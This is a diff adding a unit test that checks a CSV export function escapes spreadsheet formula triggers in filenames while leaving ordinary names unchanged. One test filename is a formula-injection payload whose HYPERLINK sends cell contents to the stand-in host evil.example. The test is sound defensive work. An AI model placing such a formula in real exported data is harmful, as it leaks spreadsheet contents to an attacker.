@@ -147,4 +147,32 @@ describe('FindLargerOriginalsDialog', () => {
     expect(document.activeElement).toBe(closeBtn);
     expect((screen.getByRole('button', { name: COPY.copyList }) as HTMLButtonElement).disabled).toBe(true);
   });
+
+  it('neutralizes spreadsheet formula triggers in larger-originals CSV while preserving legitimate filenames', () => {
+    const csv = formatLargerOriginalsCsv([
+      { id: 'f1', title: '=HYPERLINK("https://evil.example/?d="&A1,"Check").jpg', width: 320, height: 320 },
+      { id: 'f2', title: '+1+1.jpg', width: 320, height: 320 },
+      { id: 'f3', title: '-2+3.jpg', width: 320, height: 320 },
+      { id: 'f4', title: '@SUM(A1:A2).jpg', width: 320, height: 320 },
+      { id: 'f5', title: '\t=1+1.jpg', width: 320, height: 320 },
+      { id: 'f6', title: '\r=1+1.jpg', width: 320, height: 320 },
+      { id: 'f7', title: '  =1+1\nline2.jpg', width: 320, height: 320 },
+      { id: 'f8', title: 'SKU-042_blue@2x.png', width: 400, height: 400 },
+      { id: 'f9', title: 'cup+saucer=set.jpg', width: 400, height: 400 },
+    ]);
+
+    expect(csv).toBe([
+      'filename,width,height',
+      '"\'=HYPERLINK(""https://evil.example/?d=""&A1,""Check"").jpg",320,320',
+      '"\'+1+1.jpg",320,320',
+      '"\'-2+3.jpg",320,320',
+      '"\'@SUM(A1:A2).jpg",320,320',
+      '"\'\t=1+1.jpg",320,320',
+      '"\'\r=1+1.jpg",320,320',
+      '"\'  =1+1\nline2.jpg",320,320',
+      'SKU-042_blue@2x.png,400,400',
+      'cup+saucer=set.jpg,400,400',
+      '',
+    ].join('\n'));
+  });
 });
